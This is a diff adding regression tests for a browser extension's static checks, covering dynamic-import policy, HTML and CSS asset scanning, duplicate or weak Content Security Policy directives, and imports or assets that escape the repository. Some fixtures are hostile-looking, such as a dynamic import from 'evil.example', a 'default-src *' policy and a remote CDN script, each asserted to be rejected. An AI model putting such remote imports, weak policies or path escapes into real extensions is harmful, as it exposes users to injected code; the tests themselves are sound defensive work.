@@ -2,9 +2,9 @@
 // Focused regression checks for shared static tooling.
 import assert from 'node:assert/strict';
 import { execFileSync } from 'node:child_process';
-import { cp, mkdtemp, rename, rm, symlink, unlink, writeFile } from 'node:fs/promises';
+import { cp, mkdtemp, readFile, rename, rm, symlink, unlink, writeFile } from 'node:fs/promises';
 import { tmpdir } from 'node:os';
-import { join } from 'node:path';
+import { join, relative, sep } from 'node:path';
 import { fileURLToPath } from 'node:url';
 import { moduleImports, relativeImports, isInvalidRelativeImport, disallowedRuntimeImports, manifestPolicyProblems, htmlAssets, cssAssets, isRemoteAsset } from '../scripts/checks-lib.mjs';
 import { heldoutEvent } from '../eval/runner-heldout.mjs';
@@ -127,6 +127,13 @@ assert.deepEqual(
   [],
   'expressions starting with a string literal are computed dynamic imports',
 );
+assert.deepEqual(moduleImports('const o = { import() { return 1; } }; class A { import(x) { return x; } }'), [], 'object and class methods named import are not dynamic imports');
+assert.deepEqual(disallowedRuntimeImports('const o = { import() { return 1; } }; class A { import(x) { return x; } }'), [], 'methods named import are allowed by runtime import policy');
+assert.deepEqual(disallowedRuntimeImports("const o = { import(x = import('./ok.mjs')) { return x; } };"), [], 'dynamic imports inside a method default parameter are still checked');
+assert.deepEqual(disallowedRuntimeImports('const p = x; const o = { import() { return import(p); } };'), ['<computed dynamic import>'], 'dynamic imports inside a method body still fail closed');
+assert.deepEqual(disallowedRuntimeImports("import('https://evil.example/x.js')\n{ const a = 1; }"), ['https://evil.example/x.js'], 'remote dynamic import followed by an ASI block fails closed');
+assert.deepEqual(disallowedRuntimeImports("import(remote)\n{ const a = 1; }"), ['<computed dynamic import>'], 'computed dynamic import followed by an ASI block fails closed');
+assert.deepEqual(disallowedRuntimeImports('const o = { import() { return 1; } }; class A { import(x) { return x; } }'), [], 'object and class methods named import remain allowed');
 assert.deepEqual(
   disallowedRuntimeImports("import(('node:fs')); import(('./ok.mjs'));"),
   ['node:fs'],
@@ -218,6 +225,21 @@ assert.deepEqual(
   'HTML assets include srcset, inline style, and style blocks while ignoring data URLs',
 );
 assert.deepEqual(
+  htmlAssets('<img src=missing.png><script src=remote.js></script><link rel=stylesheet href=app.css>'),
+  ['missing.png', 'remote.js', 'app.css'],
+  'unquoted HTML asset attributes are scanned',
+);
+assert.deepEqual(
+  htmlAssets('<!-- <img src="commented.png"> --> <img src="./ok.png"><script>const x = \'<img src="script-text.png">\';</script>'),
+  ['./ok.png'],
+  'HTML comments and script body text do not create assets',
+);
+assert.deepEqual(
+  htmlAssets('<a href="https://example.org/page"><img src="./inside.png"></a><img src="./outside.png">'),
+  ['./inside.png', './outside.png'],
+  'anchor navigation href is ignored while nested loaded assets are kept',
+);
+assert.deepEqual(
   cssAssets('body{background:url(../img/x.png)} @import "foo.css"; @import url("bar.css?v=2");').sort(),
   ['../img/x.png', 'bar.css', 'foo.css'],
   'CSS assets include url() and quoted @import references',
@@ -254,6 +276,9 @@ const validManifest = {
   },
 };
 assert.deepEqual(manifestPolicyProblems(validManifest), []);
+assert.ok(manifestPolicyProblems({ ...validManifest, content_security_policy: { extension_pages: "default-src *; default-src 'self'; script-src 'self'; object-src 'self'" } }).some(p => /repeats directive/.test(p)), 'duplicate CSP directives are rejected even when the last directive is safe');
+assert.ok(manifestPolicyProblems({ ...validManifest, content_security_policy: { extension_pages: "default-src 'self'; script-src 'self' 'self'; object-src 'self'" } }).some(p => /repeats a source token/.test(p)), 'duplicate CSP source tokens are rejected');
+assert.ok(manifestPolicyProblems({ ...validManifest, content_security_policy: { extension_pages: "default-src 'self';; script-src 'self'; object-src 'self'" } }).some(p => /empty directive/.test(p)), 'empty CSP directives are rejected');
 assert.ok(manifestPolicyProblems({ ...validManifest, host_permissions: ['<all_urls>'] }).some(p => /host_permissions/.test(p)));
 assert.ok(manifestPolicyProblems({ ...validManifest, content_scripts: [{ matches: ['<all_urls>'] }] }).some(p => /content_scripts/.test(p)));
 assert.ok(manifestPolicyProblems({ ...validManifest, optional_permissions: ['history', 'bookmarks'] }).some(p => /optional permission/.test(p)));
@@ -327,7 +352,43 @@ try {
   const packageGate = () => execFileSync(process.execPath, ['scripts/package-extension.mjs'], {
     cwd: gateFixture, encoding: 'utf8', env: { ...process.env, THREAD_PACKAGE_OUT: 'dist/thread-extension' },
   });
+  const checkGate = () => execFileSync(process.execPath, ['scripts/check.mjs'], { cwd: gateFixture, encoding: 'utf8' });
+  const outputOf = error => String(error.stderr || '') + String(error.stdout || '');
+  assert.match(checkGate(), /check passed:/, 'check accepts the clean runtime tree');
   assert.match(packageGate(), /Packaged extension:/, 'standalone package accepts the clean runtime tree');
+  const originalManifest = await readFile(join(gateFixture, 'manifest.json'), 'utf8');
+  const duplicateCspManifest = JSON.parse(originalManifest);
+  duplicateCspManifest.content_security_policy.extension_pages = "default-src *; default-src 'self'; script-src 'self'; object-src 'self'";
+  await writeFile(join(gateFixture, 'manifest.json'), JSON.stringify(duplicateCspManifest, null, 2));
+  assert.throws(checkGate, error => error.status !== 0 && /repeats directive/.test(outputOf(error)), 'check rejects a duplicate weak CSP directive');
+  assert.throws(packageGate, error => error.status !== 0 && /repeats directive/.test(outputOf(error)), 'package rejects a duplicate weak CSP directive');
+  await writeFile(join(gateFixture, 'manifest.json'), originalManifest);
+  await writeFile(join(gateFixture, 'apps', 'r7-unquoted.html'), '<!doctype html><img src=missing-unquoted.png><script src=https://cdn.example/remote.js></script><!-- <img src="commented-missing.png"> -->\n');
+  assert.throws(checkGate, error => {
+    const output = outputOf(error);
+    return error.status !== 0 && /missing local asset missing-unquoted\.png/.test(output) && /remote asset is not allowed: https:\/\/cdn\.example\/remote\.js/.test(output);
+  }, 'check scans unquoted assets and skips commented ones');
+  await writeFile(join(gateFixture, 'apps', 'r7-unquoted.html'), '<!doctype html><img src=./day/day.css><!-- <img src="commented-missing.png"> --><script>const x = \'<img src="script-missing.png">\';</script>\n');
+  assert.match(checkGate(), /check passed:/, 'comments and script text do not trigger asset failures');
+  await unlink(join(gateFixture, 'apps', 'r7-unquoted.html'));
+  const outside = await mkdtemp(join(tmpdir(), 'thread-outside-'));
+  try {
+    await writeFile(join(outside, 'target.mjs'), 'export const value = 1;\n');
+    await writeFile(join(outside, 'outside.png'), 'not-a-real-png');
+    const toFile = (name) => {
+      let rel = relative(join(gateFixture, 'apps'), join(outside, name)).split(sep).join('/');
+      if (!rel.startsWith('.')) rel = './' + rel;
+      return rel;
+    };
+    await writeFile(join(gateFixture, 'apps', 'r7-escape.mjs'), `import '${toFile('target.mjs')}';\n`);
+    assert.throws(checkGate, error => error.status !== 0 && /escapes repository/.test(outputOf(error)), 'check rejects a relative import escaping the repository');
+    await unlink(join(gateFixture, 'apps', 'r7-escape.mjs'));
+    await writeFile(join(gateFixture, 'apps', 'r7-escape.html'), `<!doctype html><img src="${toFile('outside.png')}">\n`);
+    assert.throws(checkGate, error => error.status !== 0 && /escapes repository/.test(outputOf(error)), 'check rejects an asset escaping the repository');
+    await unlink(join(gateFixture, 'apps', 'r7-escape.html'));
+  } finally {
+    await rm(outside, { recursive: true, force: true });
+  }
   await writeFile(join(gateFixture, 'apps', 'r6-bad-import.mjs'), "import './missing-dir/';\n");
   await writeFile(join(gateFixture, 'apps', 'r6-bad-assets.html'), '<!doctype html><img srcset="missing-one.png 1x"><div style="background:url(missing-bg.png)"></div>\n');
   assert.throws(() => execFileSync(process.execPath, ['scripts/check.mjs'], { cwd: gateFixture, stdio: 'pipe' }), error => {
